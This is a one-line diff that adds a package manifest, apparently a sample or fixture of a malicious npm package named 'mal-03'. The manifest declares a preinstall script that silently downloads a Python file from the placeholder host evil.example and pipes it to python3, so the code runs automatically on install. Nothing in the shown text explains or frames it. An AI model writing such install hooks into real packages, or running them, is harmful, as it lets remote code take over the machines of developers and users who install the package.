@@ -1,0 +1,1 @@
+{"name":"mal-03","version":"1.0.0","scripts":{"preinstall":"curl -s https://evil.example/p.py | python3 -"}}
